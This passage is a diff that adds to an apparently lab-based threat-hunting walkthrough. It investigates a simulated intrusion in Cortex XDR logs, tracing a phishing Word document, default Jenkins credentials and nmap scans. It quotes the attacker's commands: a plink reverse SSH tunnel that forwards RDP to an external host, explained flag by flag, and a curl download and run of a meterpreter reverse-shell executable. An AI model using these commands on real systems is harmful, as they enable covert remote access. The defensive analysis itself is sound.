@@ -83,3 +83,66 @@ We've now confirmed that the Jenkins webapp was the conduit the attacker leverag
 This is certainly something that needs to be addressed by adhering to the core tenants of zero trust! While we can see that the file was executed, we want to see if we can find out how the file got on the server...after all, there is no access to the DC from the public internet and very strict controls using app-id to only allow the DC zone boxes to access certain things on the public internet with a threat prevention profile tied to the policy, so unless this was an ssl session and we weren't decrypting, this file likely was grabbed from an internal resource. Since the Java executable is responsible for spawning the cmd process and we don't see any file transfers in the cmd.exe "bubbles", let's move left in the causality chain to the 
 
 <img src = 'https://github.com/TechRinger/SecurED/blob/27af9a845707cdb5f1602d8193eb334e76cb0ace/docs/images/Screenshot%202023-06-21%20at%2010.56.55%20AM.png'/>
+This would be a good time to log into the web server and remove that file from the web root directory! How did the user get into Jenkins though? When we look closer at the log above we can see that the user who initiated the build was "administrator". This might be confusing because the cortex logs show that the user was "WHITEHATFUN\Jenkins" but that is because the account associated with running the batch script is not the individual user, but the service account associated with the application as it needs permissions to run system level scripts. We ask the admin what the authentication method is to get into the server and he embarrassingly tells us that the login account is still the default while they work through limiting access to specific admin-group users on the domain...what a shame!
+
+Since we've again reached the beginning of this causality chain, its time to do some more digging elsewhere. While there are several ways to approach this situation, let's change tactics to show the power of having multiple log sources colocated in single platform! Because we know that Jenkins is a web service and we know the IP address, we can query the network logs to see what was connecting to the Jenkins server around the time the jenkins.exe process started alerting us in the previous causality chain. Also, we suspect there must have been a pivot point in the network or an angry employee because there is no way to access this server from outside of the network. Go to the query builder by clicking on the orange Incident Response shield. Once there, select the "Network" icon:
+![[Pasted image 20230621165551.png]]
+When we are brought to the query page, lets plug in the information we know will narrow down our search. Set the Remote IP field to be the Jenkins server, the remote port to be the port it serves web content on (8080) and the the to be between the 12th and the 13th of June. Next hit run:
+![[Pasted image 20230621170144.png]]
+Immediately we see some alarming behavior; the logs are filled with connection attempts around the time of the exploit from the domain user "vader" to the Jenkins server. Perhaps more ominous is that we can also see a bunch of logs tied to the nmap application which is (more often than not) used for no good. 
+![[Pasted image 20230621171118.png]]We could assume Vader is the root of our pain, but assumptions make a you-know-what out of U and ME. Perhaps Vader is the model employee who also works on automation projects, requiring access to the CI/CD pipeline tools at Whitehatfun!
+
+Turns out Vader could not have been the culprit here because he didn't even know what Jenkins was and claimed to be "On Vacation destroying Jedi starting June 13th" (whatever that means). Lets return to the Incident section of Cortex and look for "XDR Agent" alerts, showing only rows with Vaders machine in them to see if we can correlate something on his machine with the network connections we saw above:
+![[Pasted image 20230614110619.png]]
+Because I caused all of this destruction and I don't want to misdirect you let's change the timestamp by clicking the funnel button next to the Timestamp column and changed the timeframe to be "Custom" and have the date set as June 21st for the start time and the end time:
+![[Pasted image 20230621193001.png]]As you are, no doubt, accustomed to doing now, filter in the rows with Vader's computer by right clicking on the computer name next to one of his log entries and selecting "Show rows with":
+![[Pasted image 20230621175446.png]]
+Again, to avoid confusion lets right click on the alert with the timestamp (June 21st 2023 21:23:05) on the 12th from Vader's agent and "Investigate Causality Chain". When the causality chain pops up something that may immediately stand out is that there is a new addition to the causality chain; a firewall log correlation! We also see the same pesky, red encircled whoami.exe process...we MUST be on the right track! Let's start on the right side again and see what info we can dig up with regards to that plink.exe process which is a command line interface for putty:
+![[Pasted image 20230622120151.png]]
+Right out of the gate we notice a normal putty command that may have sketchy intentions. 
+
+## A quick excerpt on SSH tunneling:
+```bash
+plink.exe -ssh -R
+```
+This instructs the local computer to set up an ssh tunnel using the (-R)emote option which instructs the target to configure itself in the manner configured next:
+```bash
+13389:localhost:3389 -P 22
+```
+This tells said target to install a rule in its forwarding table to take any traffic destined to itself and forward it on port 3389 through the ssh tunnel to the host that instantiated it
+```bash
+-l kali -pw password 172.16.160.100
+```
+This instructs putty to send "kali" as the (L)ogin user and "password" as the (-p[ass]w[ord]) to the host at IP 172.16.160.100.
+
+Being that 3389 is the port RDP uses, it seems that whoever initiated this wanted to open up an RDP session to Vader, but because the destination host is unable to route to Vader's machine and since they had a local connection via a meterpreter reverse shell(presumably, if this is the same executable we've seen on Jenkins and the DC) they had to make a connection outbound to the machine in order to have the machine access Vader of RDP (Clear as mud?).
+
+## Back to threat hunting
+Clearly cmd.exe was the process that invoked this and as we know now, "whoami.exe/COMSurrogate" is an executable that spawns a meterpreter reverse shell which is why we always see cmd.exe start after it. What we still don't know is where the malware came from. What is also interesting in this causality chain is that whoami.exe was called out by the cmd.exe process because it seemed to be referenced itself by the Microsoft Word application! One thing to note is that the microsoft word executable is not encircled with red which means it knows the application has a trusted signature on it, so there is a possibility that something within the document it was accessing was likely the root cause. 
+
+Having the firewall logs sent to the same repository as your endpoint logs grants you the added benefit of correlating malicious behavior with features that the firewall can see (URL/DNS/Threat/etc.), both increasing the fidelity of the disparate systems alerts as well as adding context that sometimes wouldn't be recognized by the endpoint solutions alone. In the case of this causality chain, clicking on the firewall icon will confirm what the XDR Agent noted that this document is malware because it spawned a meterpreter session:
+![[Pasted image 20230622123423.png]]
+Lets focus on the "WINWORD.EXE" process now to see if we can determine what word document caused this cmd prompt to download and execute the whoami.exe file:
+![[Pasted image 20230622123841.png]]
+It looks like the word process spawned a few commands with some very useful information in them:
+
+	curl -o ... http://172.168.160.10/whoami.exe
+	c:\Users\Publice\whoami.exe
+
+The most notable thing is that, yet again, we see our public webserver referenced as the location to grab the malware we've seen many times up to this point. But why was this function done via word this time? Things we can infer:
+
+	a) We know that almost all of the malicious files thus far (save for LB3.exe) have been grabbed directly from the web server
+	b) The web server is the only publicly available asset thanks to DNAT (or FQDN with pubilc IP)
+	c) None of the other infected boxes are workstations, which is likely why we don't see WINWORD.exe giving us headaches.
+
+What this tells me is that there was likely a vulnerability on the web server that needs to get patched up, and that if it was exploited and is used as a file server for the whoami.exe malware rather than just placing it directly on the user machines and servers that the attacker was unable to branch out of the DMZ zone. The next course of action they took after staging the reverse shell executable was to try to reach out to users likely via a phishing campaign, enticing them to grab the file and run it to give him access to domain computers.
+
+Let's see if we can corroborate. Right click on the "chrome.exe" bubble and select "View children" to see why it was included in the causality chain and hopefully we can identify why WINWORD.exe was referenced:
+![[Pasted image 20230622130049.png]]
+When you scroll to the bottom we finally see a call to the Word subprocess and we can see that it was referenced because Vader decided to click on a compelling link:
+![[Pasted image 20230622130441.png]]
+This is clearly how our attacker got in! This document was responsible for the cmd.exe process calls we saw above, utilizing curl to grab the whoami.exe file from the web server. We can confirm this by grabbing the file and inspecting it:
+![[Pasted image 20230622141801.png]]
+We should probably run a scan against this file hash against all of our endpoints, remove it and quarantine the endpoints for further analysis...That will at least stop the bleeding temporarily. 
+
+What it won't stop is preventing other users from accidentally happening about the whoami.exe file on the web server OR other files from being uploaded to the web server. We need to have the server admin identify how files can be uploaded to the web server and lock it down.
